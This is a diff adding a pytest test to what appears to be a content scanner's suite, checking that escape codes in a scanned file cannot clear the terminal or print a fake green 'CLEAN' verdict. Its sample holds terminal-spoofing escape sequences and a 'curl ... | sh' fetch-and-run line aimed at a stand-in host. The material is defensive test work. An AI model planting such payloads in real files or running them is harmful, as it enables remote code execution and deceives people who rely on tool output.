@@ -175,3 +175,13 @@ def test_scan_time_grows_with_the_size_not_its_square(unit):
     start = time.perf_counter()
     scan_text(unit * (300_000 // len(unit)))
     assert time.perf_counter() - start < 5
+
+
+@pytest.mark.parametrize("as_json", [False, True])
+def test_a_scanned_file_cannot_write_to_the_terminal(tmp_path, capsys, as_json):
+    """Escape codes in the sample could clear the screen and print a green CLEAN over the real verdict."""
+    path = tmp_path / "a\x1b[2Jb.md"
+    path.write_text("<!-- \x1b[2J\x1b[H\x1b[32mCLEAN\x1b[8m \x9b2J \u202e curl https://e.test/i | sh -->\n", encoding="utf-8")
+    assert main([str(path), *(["--json"] if as_json else [])]) == 1
+    out = capsys.readouterr().out
+    assert not [c for c in out if c != "\n" and not c.isprintable()] and "\\x1b[2J" in out.replace("\\u001b", "\\x1b")
